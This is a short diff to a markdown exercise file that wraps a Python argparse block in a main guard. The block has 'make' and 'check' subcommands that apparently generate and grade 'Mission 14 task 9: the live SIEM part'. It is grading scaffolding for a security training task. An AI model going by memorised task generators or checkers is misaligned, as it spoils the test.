-       p = argparse.ArgumentParser(description='Mission 14 task 9: the live SIEM part')
-       sub = p.add_subparsers(dest='cmd', required=True)
-       m = sub.add_parser('make')
-       m.add_argument('--seed', type=int, required=True)
-       m.add_argument('--out', required=True)
-       c = sub.add_parser('check')
-       c.add_argument('state')
-       c.add_argument('answer')
-       args = p.parse_args()
-       if args.cmd == 'make':
-           make(args.seed, args.out)
-       else:
-           sys.exit(0 if check(args.state, args.answer) else 1)
-   ```
+    if __name__ == '__main__':
+        p = argparse.ArgumentParser(description='Mission 14 task 9: the live SIEM part')
+        sub = p.add_subparsers(dest='cmd', required=True)
+        m = sub.add_parser('make')
+        m.add_argument('--seed', type=int, required=True)
+        m.add_argument('--out', required=True)
+        c = sub.add_parser('check')
+        c.add_argument('state')
+        c.add_argument('answer')
+        args = p.parse_args()
+        if args.cmd == 'make':
+            make(args.seed, args.out)
+        else:
+            sys.exit(0 if check(args.state, args.answer) else 1)
+    ```
 
 ## What to hand in
 
